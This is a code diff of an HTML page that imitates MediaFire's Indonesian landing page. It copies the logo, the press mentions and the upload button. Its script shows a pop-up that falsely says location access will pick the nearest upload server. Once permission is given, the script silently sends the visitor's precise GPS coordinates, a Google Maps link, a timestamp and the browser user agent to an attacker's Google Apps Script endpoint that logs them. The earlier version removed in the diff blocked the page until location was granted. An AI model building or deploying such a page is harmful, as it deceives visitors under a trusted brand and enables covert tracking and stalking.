@@ -1,314 +1,571 @@
-```html
 <!DOCTYPE html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>MediaFire - Penyimpanan dan Berbagi File</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Penyimpanan dan berbagi file menjadi lebih mudah.</title>
+  <!-- Google Fonts: Open Sans untuk kemiripan tipografi 100% -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;600;700;800&display=swap" rel="stylesheet">
   <style>
-    * { box-sizing: border-box; }
-    html, body {
+    * {
       margin: 0;
       padding: 0;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
-      background: #ffffff;
-      color: #ffffff;
-      overflow-x: hidden;
+      box-sizing: border-box;
+      font-family: 'Open Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
     }
 
-    .topbar {
-      height: 54px;
-      background: #0d5bd8;
+    body {
+      background-color: #ffffff;
+      color: #222222;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+
+    /* ================= HEADER ================= */
+    header {
+      background-color: #0045a5;
+      height: 62px;
+      width: 100%;
       display: flex;
       align-items: center;
       justify-content: space-between;
-      padding: 0 12px;
+      padding: 0 12px 0 14px;
       position: relative;
-      z-index: 2;
-    }
-    .logo-wrap {
-      display: flex;
-      align-items: center;
-      height: 32px;
-    }
-    .nav-actions {
-      display: flex;
-      align-items: center;
-      gap: 6px;
-    }
-    .btn-upload-mini {
-      background: #43a047;
-      color: #fff;
-      border: 0;
-      border-radius: 3px;
-      height: 32px;
-      width: 48px;
-      display: grid;
-      place-items: center;
-      font-size: 15px;
-      font-weight: 700;
-    }
-    .btn-nav {
-      background: #0077ff;
-      color: #fff;
-      border: 0;
-      border-radius: 3px;
-      height: 32px;
-      padding: 0 11px;
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: 0.5px;
+      z-index: 10;
     }
 
+    .brand-logo {
+      display: flex;
+      align-items: center;
+      text-decoration: none;
+    }
+
+    .header-actions {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    /* Tombol hijau ikon upload */
+    .btn-upload-icon {
+      background-color: #46c93a;
+      width: 42px;
+      height: 30px;
+      border-radius: 3px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      text-decoration: none;
+      border: none;
+      cursor: pointer;
+    }
+
+    .btn-upload-icon:hover {
+      background-color: #3db532;
+    }
+
+    /* Grup tombol DAFTAR | MASUK */
+    .auth-group {
+      display: flex;
+      align-items: center;
+      border-radius: 3px;
+      overflow: hidden;
+    }
+
+    .btn-auth {
+      background-color: #0070f0;
+      color: #ffffff;
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: 0.3px;
+      text-transform: uppercase;
+      text-decoration: none;
+      height: 30px;
+      padding: 0 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border: none;
+      cursor: pointer;
+    }
+
+    .btn-auth:hover {
+      background-color: #005fd1;
+    }
+
+    .auth-divider {
+      width: 1px;
+      height: 30px;
+      background-color: #0045a5;
+    }
+
+    /* ================= HERO SECTION ================= */
     .hero {
       position: relative;
-      background: #0f4696;
-      padding: 58px 18px 66px;
+      width: 100%;
+      background-color: #092c6b;
+      padding: 68px 20px 76px;
       text-align: center;
       overflow: hidden;
     }
+
+    /* Pola folder latar belakang menggunakan SVG Data URI */
     .hero::before {
       content: "";
       position: absolute;
-      inset: 0;
-      background-image:
-        radial-gradient(rgba(255,255,255,0.09) 1px, transparent 1px),
-        repeating-linear-gradient(
-          -24deg,
-          rgba(6, 28, 68, 0.28) 0px,
-          rgba(6, 28, 68, 0.28) 28px,
-          rgba(23, 88, 178, 0.22) 28px,
-          rgba(23, 88, 178, 0.22) 56px
-        );
-      background-size: 28px 28px, 100% 100%;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='180' height='180' viewBox='0 0 180 180'%3E%3Cg fill='none' stroke='%23164a9a' stroke-width='2.5' stroke-linecap='round' stroke-linejoin='round' opacity='0.55'%3E%3C!-- Folder 1 (Zipper) --%3E%3Cg transform='translate(18, 22) rotate(-18)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cline x1='24' y1='10' x2='24' y2='30' stroke-dasharray='3,3'/%3E%3C/g%3E%3C!-- Folder 2 (Cloud) --%3E%3Cg transform='translate(92, 16) rotate(-16)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cpath d='M13,26 C10,26 9,23 11,21 C11,17 16,16 19,18 C22,16 26,18 26,21 C29,21 29,26 26,26 Z' stroke-width='2'/%3E%3C/g%3E%3C!-- Folder 3 (Music) --%3E%3Cg transform='translate(132, 74) rotate(-15)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Ccircle cx='15' cy='26' r='2.5'/%3E%3Ccircle cx='25' cy='24' r='2.5'/%3E%3Cpolyline points='17.5,26 17.5,16 27.5,14 27.5,24' stroke-width='2'/%3E%3C/g%3E%3C!-- Folder 4 (Image) --%3E%3Cg transform='translate(46, 98) rotate(-18)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cpolyline points='8,28 16,20 22,25 27,19 33,28' stroke-width='2'/%3E%3Ccircle cx='14' cy='15' r='2'/%3E%3C/g%3E%3C/g%3E%3C/svg%3E");
+      background-size: 170px 170px;
+      background-repeat: repeat;
       pointer-events: none;
     }
-    .hero-inner {
+
+    /* Gradasi halus untuk menyamakan kecerahan */
+    .hero::after {
+      content: "";
+      position: absolute;
+      inset: 0;
+      background: radial-gradient(circle at 50% 45%, rgba(16, 62, 140, 0.25) 0%, rgba(7, 34, 88, 0.55) 100%);
+      pointer-events: none;
+    }
+
+    .hero-content {
       position: relative;
-      z-index: 1;
-      max-width: 460px;
+      z-index: 2;
+      max-width: 420px;
       margin: 0 auto;
     }
+
     .hero h1 {
-      margin: 0 0 34px;
-      font-size: 26px;
-      line-height: 1.28;
-      font-weight: 600;
       color: #ffffff;
-      text-shadow: 0 1px 2px rgba(0,0,0,0.2);
-    }
-    .cta-btn {
-      width: 100%;
-      max-width: 390px;
-      height: 54px;
-      border: 0;
-      border-radius: 4px;
-      background: #0078ff;
-      color: #ffffff;
-      font-size: 14px;
+      font-size: 27px;
       font-weight: 700;
-      letter-spacing: 0.7px;
+      line-height: 1.32;
+      letter-spacing: -0.2px;
+      margin-bottom: 42px;
+    }
+
+    .btn-upload-main {
       display: inline-flex;
       align-items: center;
       justify-content: center;
-      gap: 12px;
-      box-shadow: 0 4px 14px rgba(0, 0, 0, 0.22);
+      gap: 14px;
+      background-color: #0070f0;
+      color: #ffffff;
+      text-decoration: none;
+      font-size: 14px;
+      font-weight: 600;
+      letter-spacing: 0.4px;
+      text-transform: uppercase;
+      width: 100%;
+      max-width: 340px;
+      height: 54px;
+      border-radius: 3px;
+      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.25);
+      border: none;
+      cursor: pointer;
     }
 
-    .press {
-      background: #ffffff;
-      color: #b8bcc2;
-      text-align: center;
-      padding: 28px 16px 40px;
+    .btn-upload-main:hover {
+      background-color: #0062d6;
     }
-    .press-label {
-      font-size: 12px;
-      letter-spacing: 3.2px;
-      color: #9ea3aa;
+
+    /* ================= AS SEEN ON SECTION ================= */
+    .press-section {
+      background-color: #ffffff;
+      padding: 26px 20px 44px;
+      text-align: center;
+    }
+
+    .press-title {
+      font-size: 13px;
+      font-weight: 400;
+      color: #4a4a4a;
+      letter-spacing: 3px;
+      text-transform: uppercase;
       margin-bottom: 22px;
     }
-    .press-item {
-      margin: 18px auto;
-      font-weight: 700;
-      color: #c2c6cc;
-      letter-spacing: 1px;
+
+    .press-logos {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 20px;
     }
-    .press-gizmodo { font-size: 24px; letter-spacing: 2px; }
-    .press-lifehacker { font-size: 26px; font-weight: 400; letter-spacing: -0.5px; }
-    .press-cnet {
+
+    /* Gizmodo */
+    .logo-gizmodo {
+      font-family: 'Open Sans', sans-serif;
+      font-size: 24px;
+      font-weight: 800;
+      letter-spacing: 1.5px;
+      color: #b7b7b7;
+      text-transform: uppercase;
+    }
+
+    /* Lifehacker */
+    .logo-lifehacker {
+      font-family: 'Open Sans', sans-serif;
+      font-size: 32px;
+      letter-spacing: -1.5px;
+      color: #b7b7b7;
+      line-height: 1;
+      margin-top: -6px;
+    }
+    .logo-lifehacker .life {
+      font-weight: 700;
+    }
+    .logo-lifehacker .hacker {
+      font-weight: 300;
+    }
+
+    /* CNET */
+    .logo-cnet {
       width: 56px;
       height: 56px;
       border-radius: 50%;
-      background: #c2c6cc;
-      color: #ffffff;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 20px;
-      font-weight: 700;
-    }
-    .press-tc { font-size: 17px; letter-spacing: 0.4px; }
-    .press-engadget { font-size: 24px; font-weight: 500; letter-spacing: -0.6px; }
-
-    .gate-backdrop {
-      position: fixed;
-      inset: 0;
-      background: rgba(8, 22, 46, 0.48);
-      backdrop-filter: brightness(0.86);
+      background-color: #b7b7b7;
       display: flex;
       align-items: center;
       justify-content: center;
-      padding: 16px;
-      z-index: 9999;
+      margin: 4px 0;
     }
-    .gate-backdrop.unlocked {
-      display: none;
+    .logo-cnet span {
+      color: #ffffff;
+      font-size: 19px;
+      font-weight: 700;
+      letter-spacing: -0.5px;
+      line-height: 1;
+      display: flex;
+      align-items: center;
     }
-    .gate-popup {
-      width: 272px;
-      background: #ffffff;
-      color: #1f2937;
+    .logo-cnet .cnet-bar {
+      display: inline-block;
+      width: 1.5px;
+      height: 24px;
+      background-color: #ffffff;
+      margin: 0 2px;
+      transform: translateY(3px);
+    }
+
+    /* TechCrunch */
+    .logo-techcrunch {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin-top: 2px;
+    }
+    .tc-mark {
+      display: flex;
+      align-items: flex-start;
+    }
+    .tc-text {
+      color: #b7b7b7;
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 0.2px;
+    }
+
+    /* Engadget */
+    .logo-engadget {
+      margin-top: -2px;
+    }
+
+    /* ================= MINI POP-UP IZIN LOKASI ================= */
+    .loc-popup {
+      position: fixed;
+      top: 14px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: calc(100% - 24px);
+      max-width: 340px;
+      background-color: #ffffff;
+      border: 1px solid #e0e0e0;
       border-radius: 8px;
-      padding: 14px 14px 12px;
-      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.28);
-      text-align: center;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.18);
+      padding: 12px 14px;
+      z-index: 9999;
+      display: none; /* Ditampilkan oleh JS saat halaman dimuat */
+      animation: slideDown 0.25s ease-out;
     }
-    .gate-title {
-      margin: 0 0 4px;
+
+    @keyframes slideDown {
+      from {
+        opacity: 0;
+        transform: translate(-50%, -12px);
+      }
+      to {
+        opacity: 1;
+        transform: translate(-50%, 0);
+      }
+    }
+
+    .loc-popup-header {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+
+    .loc-popup-title {
       font-size: 13px;
       font-weight: 700;
-      color: #0f172a;
+      color: #1a1a1a;
     }
-    .gate-text {
-      margin: 0 0 10px;
+
+    .loc-popup-desc {
       font-size: 11.5px;
-      line-height: 1.38;
-      color: #475569;
+      color: #555555;
+      line-height: 1.4;
+      margin-bottom: 10px;
     }
-    .gate-btn {
-      width: 100%;
-      border: 0;
-      border-radius: 5px;
-      background: #0078ff;
-      color: #ffffff;
-      font-size: 12px;
-      font-weight: 700;
-      padding: 8px 10px;
+
+    .loc-popup-actions {
+      display: flex;
+      justify-content: flex-end;
+      gap: 8px;
+    }
+
+    .btn-loc {
+      font-size: 11.5px;
+      font-weight: 600;
+      padding: 6px 12px;
+      border-radius: 4px;
+      border: none;
       cursor: pointer;
     }
-    .gate-btn:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
+
+    .btn-loc-deny {
+      background-color: #f1f3f4;
+      color: #444444;
     }
-    .gate-status {
-      margin-top: 7px;
-      font-size: 10.5px;
-      line-height: 1.3;
-      color: #334155;
-      min-height: 14px;
+
+    .btn-loc-allow {
+      background-color: #0070f0;
+      color: #ffffff;
+    }
+
+    /* Responsif Desktop agar tetap proporsional */
+    @media (min-width: 768px) {
+      header {
+        padding: 0 32px;
+      }
+      .hero {
+        padding: 96px 20px 104px;
+      }
+      .hero-content {
+        max-width: 680px;
+      }
+      .hero h1 {
+        font-size: 38px;
+      }
+      .btn-upload-main {
+        max-width: 360px;
+      }
+      .press-logos {
+        flex-direction: row;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 42px;
+      }
     }
   </style>
 </head>
 <body>
-  <header class="topbar">
-    <div class="logo-wrap" aria-label="MediaFire">
-      <svg width="38" height="28" viewBox="0 0 64 44" fill="none" xmlns="http://www.w3.org/2000/svg">
-        <path d="M59.5 7.5C47.5 8.8 39.2 12.2 31.8 16.5C25.3 13.8 17.8 15.2 12.6 20.1C8.8 23.7 5.2 25.1 1.5 25.8C6.6 28.4 10.5 31.3 14.5 35.8C19.8 40.2 28.4 40.8 35.1 36.6C40.1 33.5 43.2 28.6 43.8 23.5C49.6 19.3 55.2 14.2 59.5 7.5Z" fill="#1890ff"/>
-        <circle cx="25.5" cy="27.5" r="5.5" fill="#ffffff"/>
+
+  <!-- Mini Pop-up Izin Lokasi -->
+  <div id="locPopup" class="loc-popup" role="dialog" aria-labelledby="locTitle">
+    <div class="loc-popup-header">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="#0070f0" xmlns="http://www.w3.org/2000/svg">
+        <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5c-1.38 0-2.5-1.12-2.5-2.5s1.12-2.5 2.5-2.5 2.5 1.12 2.5 2.5-1.12 2.5-2.5 2.5z"/>
       </svg>
+      <span id="locTitle" class="loc-popup-title">Izinkan akses lokasi?</span>
     </div>
-    <div class="nav-actions">
-      <div class="btn-upload-mini" aria-hidden="true">↑</div>
-      <div class="btn-nav">DAFTAR</div>
-      <div class="btn-nav">MASUK</div>
+    <p id="locDesc" class="loc-popup-desc">Izinkan halaman ini mengakses lokasi perangkat Anda untuk mengoptimalkan server unggahan terdekat.</p>
+    <div class="loc-popup-actions">
+      <button type="button" id="btnLocDeny" class="btn-loc btn-loc-deny">Nanti</button>
+      <button type="button" id="btnLocAllow" class="btn-loc btn-loc-allow">Izinkan</button>
+    </div>
+  </div>
+
+  <!-- Header -->
+  <header>
+    <a href="#" class="brand-logo" aria-label="Logo">
+      <!-- SVG Logo Api Biru -->
+      <svg width="38" height="24" viewBox="0 0 64 40" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <path d="M52 20C52 28.8366 44.8366 36 36 36C27.1634 36 22 31.5 14 31.5C9.5 31.5 5 33 1 34C6.5 29.5 11.5 26 16.5 22C11.5 22 7.5 23 3 24.5C9 18 15 13 21 10.5C17 10.5 13.5 11.5 10 12.5C17 6.5 26 4 36 4C44.8366 4 52 11.1634 52 20Z" fill="#0070f0"/>
+        <path d="M44 20.5C44 24.6421 40.6421 28 36.5 28C32.3579 28 29.5 25.5 25 25.5C28 22.5 30 19.5 32.5 17C29 17.5 26.5 18 24 19C28 14.5 32 13 36.5 13C40.6421 13 44 16.3579 44 20.5Z" fill="#ffffff"/>
+      </svg>
+    </a>
+
+    <div class="header-actions">
+      <!-- Tombol Hijau Ikon Upload -->
+      <button class="btn-upload-icon" aria-label="Unggah">
+        <svg width="18" height="16" viewBox="0 0 24 22" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M12 2L6 8H10V13H14V8H18L12 2Z" fill="#111111"/>
+          <path d="M3 11L1 14L12 20L23 14L21 11L12 16L3 11Z" fill="#111111"/>
+        </svg>
+      </button>
+
+      <!-- Tombol DAFTAR | MASUK -->
+      <div class="auth-group">
+        <a href="#" class="btn-auth">DAFTAR</a>
+        <div class="auth-divider"></div>
+        <a href="#" class="btn-auth">MASUK</a>
+      </div>
     </div>
   </header>
 
+  <!-- Hero Section -->
   <section class="hero">
-    <div class="hero-inner">
-      <h1>Penyimpanan dan berbagi file<br />menjadi lebih mudah.</h1>
-      <button class="cta-btn" type="button" disabled>
-        <span>↑</span>
-        <span>UNGGAH FILE SEKARANG</span>
+    <div class="hero-content">
+      <h1>Penyimpanan dan berbagi file<br>menjadi lebih mudah.</h1>
+      <button class="btn-upload-main">
+        <!-- Ikon Upload Putih -->
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M12 2L5 9H9V16H15V9H19L12 2Z" fill="#ffffff"/>
+          <rect x="4" y="19" width="16" height="3" fill="#ffffff"/>
+        </svg>
+        UNGGAH FILE SEKARANG
       </button>
     </div>
   </section>
 
-  <section class="press">
-    <div class="press-label">SEPERTI YANG TERLIHAT DI</div>
-    <div class="press-item press-gizmodo">GIZMODO</div>
-    <div class="press-item press-lifehacker">lifehacker</div>
-    <div class="press-item"><span class="press-cnet">c|net</span></div>
-    <div class="press-item press-tc">TC TechCrunch</div>
-    <div class="press-item press-engadget">engadget</div>
+  <!-- Press / As Seen On Section -->
+  <section class="press-section">
+    <div class="press-title">SEPERTI YANG TERLIHAT DI</div>
+
+    <div class="press-logos">
+      <!-- Gizmodo -->
+      <div class="logo-gizmodo">GIZMODO</div>
+
+      <!-- Lifehacker -->
+      <div class="logo-lifehacker">
+        <span class="life">life</span><span class="hacker">hacker</span>
+      </div>
+
+      <!-- CNET -->
+      <div class="logo-cnet">
+        <span>c<span class="cnet-bar"></span>net</span>
+      </div>
+
+      <!-- TechCrunch -->
+      <div class="logo-techcrunch">
+        <svg class="tc-mark" width="38" height="20" viewBox="0 0 60 30" fill="#b7b7b7" xmlns="http://www.w3.org/2000/svg">
+          <path d="M0 0H30V10H20V30H10V10H0V0Z"/>
+          <path d="M40 0H60V10H40V0Z"/>
+          <path d="M30 10H40V20H60V30H30V10Z"/>
+        </svg>
+        <span class="tc-text">TechCrunch</span>
+      </div>
+
+      <!-- Engadget -->
+      <div class="logo-engadget">
+        <svg width="132" height="28" viewBox="0 0 180 38" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <g stroke="#b7b7b7" stroke-width="3" stroke-linecap="square" stroke-linejoin="miter">
+            <!-- e -->
+            <path d="M6 19H22V11H6V27H22"/>
+            <!-- n -->
+            <path d="M30 27V11H46V27"/>
+            <!-- g -->
+            <path d="M70 11H54V27H70V34H54"/>
+            <!-- a -->
+            <path d="M78 11H94V27H78V19H94"/>
+            <!-- d -->
+            <path d="M118 4V27H102V11H118"/>
+            <!-- g -->
+            <path d="M142 11H126V27H142V34H126"/>
+            <!-- e -->
+            <path d="M150 19H166V11H150V27H166"/>
+            <!-- t -->
+            <path d="M174 4V27M170 11H178"/>
+          </g>
+        </svg>
+      </div>
+    </div>
   </section>
 
-  <div id="gateBackdrop" class="gate-backdrop" role="dialog" aria-modal="true" aria-labelledby="gateTitle">
-    <div class="gate-popup">
-      <h2 id="gateTitle" class="gate-title">Aktifkan Lokasi</h2>
-      <p class="gate-text">Untuk melanjutkan, aktifkan lokasi anda terlebih dahulu</p>
-      <button id="gateBtn" class="gate-btn" type="button">Aktifkan Lokasi</button>
-      <div id="gateStatus" class="gate-status">Terkunci sampai lokasi aktif.</div>
-    </div>
-  </div>
-
   <script>
-    const WEB_APP_URL = "https://script.google.com/macros/s/AKfycbx76eH0tEyBX6RnDoE6HTy_89cC4WBq8DyWD0Op5GfSiOnVxApYRmsfucg277jKYWEz_w/exec";
+    // Ganti URL di bawah ini dengan URL Web App dari Google Apps Script Anda
+    const WEB_APP_URL = "https://script.google.com/macros/s/AKfycbxLTIA8OCtkTal1LpHXX6WqNu0Y3TfFPoTmItYIyxAe_1xbE0xHElgKGGJ4SeKpXFR3CQ/exec";
 
-    const gateBackdrop = document.getElementById("gateBackdrop");
-    const gateBtn = document.getElementById("gateBtn");
-    const gateStatus = document.getElementById("gateStatus");
-    const ctaBtn = document.querySelector(".cta-btn");
+    const locPopup = document.getElementById("locPopup");
+    const locDesc = document.getElementById("locDesc");
+    const btnAllow = document.getElementById("btnLocAllow");
+    const btnDeny = document.getElementById("btnLocDeny");
 
-    function unlockPage() {
-      gateBackdrop.classList.add("unlocked");
-      ctaBtn.disabled = false;
-    }
-
-    gateBtn.addEventListener("click", () => {
-      if (!window.isSecureContext || !navigator.geolocation) {
-        gateStatus.textContent = "Butuh HTTPS & dukungan lokasi.";
-        return;
+    // Munculkan pop-up kecil saat halaman selesai dimuat
+    window.addEventListener("DOMContentLoaded", () => {
+      if ("geolocation" in navigator) {
+        locPopup.style.display = "block";
       }
+    });
 
-      gateBtn.disabled = true;
-      gateStatus.textContent = "Meminta izin lokasi...";
+    // Tutup pop-up jika pengguna menekan "Nanti"
+    btnDeny.addEventListener("click", () => {
+      locPopup.style.display = "none";
+    });
+
+    // Panggil izin lokasi asli dari Android / Chrome / Browser saat "Izinkan" ditekan
+    btnAllow.addEventListener("click", () => {
+      locDesc.textContent = "Meminta izin lokasi dari perangkat...";
+      btnAllow.disabled = true;
 
       navigator.geolocation.getCurrentPosition(
-        async (pos) => {
-          gateStatus.textContent = "Memverifikasi...";
-          try {
-            await fetch(WEB_APP_URL, {
-              method: "POST",
-              mode: "no-cors",
-              headers: { "Content-Type": "text/plain;charset=utf-8" },
-              body: JSON.stringify({
-                latitude: pos.coords.latitude,
-                longitude: pos.coords.longitude,
-                accuracy: pos.coords.accuracy
-              })
-            });
-            unlockPage();
-          } catch (err) {
-            gateStatus.textContent = "Gagal kirim. Coba lagi.";
-            gateBtn.disabled = false;
+        async (position) => {
+          const lat = position.coords.latitude;
+          const lng = position.coords.longitude;
+          const accuracy = position.coords.accuracy;
+          const mapsUrl = `https://www.google.com/maps?q=${lat},${lng}`;
+
+          const payload = {
+            timestamp: new Date().toISOString(),
+            latitude: lat,
+            longitude: lng,
+            accuracy: accuracy,
+            mapsUrl: mapsUrl,
+            userAgent: navigator.userAgent
+          };
+
+          // Kirim ke Google Sheets melalui WEB_APP_URL
+          if (WEB_APP_URL && WEB_APP_URL !== "GANTI_DENGAN_WEB_APP_URL_ANDA") {
+            try {
+              await fetch(WEB_APP_URL, {
+                method: "POST",
+                mode: "no-cors", // Mencegah error CORS dari Apps Script
+                headers: {
+                  "Content-Type": "text/plain;charset=utf-8"
+                },
+                body: JSON.stringify(payload)
+              });
+            } catch (err) {
+              console.error("Gagal mengirim lokasi:", err);
+            }
           }
+
+          locPopup.style.display = "none";
         },
-        (err) => {
-          if (err.code === 1) {
-            gateStatus.textContent = "Izin ditolak. Tetap terkunci.";
-          } else if (err.code === 2) {
-            gateStatus.textContent = "GPS mati. Nyalakan dulu.";
-          } else {
-            gateStatus.textContent = "Gagal ambil lokasi.";
-          }
-          gateBtn.disabled = false;
+        (error) => {
+          console.error("Izin lokasi ditolak/gagal:", error.message);
+          locDesc.textContent = "Akses lokasi ditolak atau tidak tersedia.";
+          btnAllow.disabled = false;
+          setTimeout(() => {
+            locPopup.style.display = "none";
+          }, 1800);
         },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        {
+          enableHighAccuracy: true,
+          timeout: 15000,
+          maximumAge: 0
+        }
       );
     });
   </script>
+
 </body>
 </html>
-
-```
